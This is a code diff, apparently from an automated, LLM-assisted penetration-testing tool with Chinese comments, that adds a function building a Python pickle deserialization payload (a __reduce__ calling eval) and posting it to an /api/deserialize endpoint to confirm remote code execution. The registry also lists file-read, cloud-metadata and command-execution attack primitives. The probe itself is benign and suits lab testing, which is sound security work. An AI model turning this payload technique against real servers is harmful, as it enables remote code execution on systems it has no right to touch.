@@ -105,11 +105,39 @@ def _deser_probe_code() -> str:
     )
 
 
+def _deser_python(facts: list[Fact], base_url: str) -> Realization:
+    """Python pickle 反序列化 → RCE：POST /api/deserialize（base64 载荷）。"""
+    import base64
+    import pickle
+
+    class _Eval:
+        def __reduce__(self):
+            return (eval, ("6*7",))
+
+    probe = base64.b64encode(pickle.dumps(_Eval())).decode()
+    control = base64.b64encode(pickle.dumps("benign-control")).decode()
+    return Realization(
+        primitive="python.pickle",
+        tool="http_request",
+        args={"method": "POST",
+              "url": f"{_base_of(facts, base_url)}/api/deserialize",
+              "body": probe,
+              "headers": {"Content-Type": "application/octet-stream"}},
+        control_args={"method": "POST",
+                      "url": f"{_base_of(facts, base_url)}/api/deserialize",
+                      "body": control,
+                      "headers": {"Content-Type": "application/octet-stream"}},
+        signal={"kind": "body_regex", "pattern": r'"result":\s*"?42"?'},
+        bind={"user": "lab"},
+    )
+
+
 #: 原语 → 实现器。没有条目的原语走"提示 LLM"降级路径。
 REALIZERS: dict[str, Callable[[list[Fact], str], Realization]] = {
     "http.read_file": _read_file,
     "cloud.metadata": _cloud_metadata,
     "cmd.exec": _cmd_exec,
+    "python.pickle": _deser_python,
 }
 
 
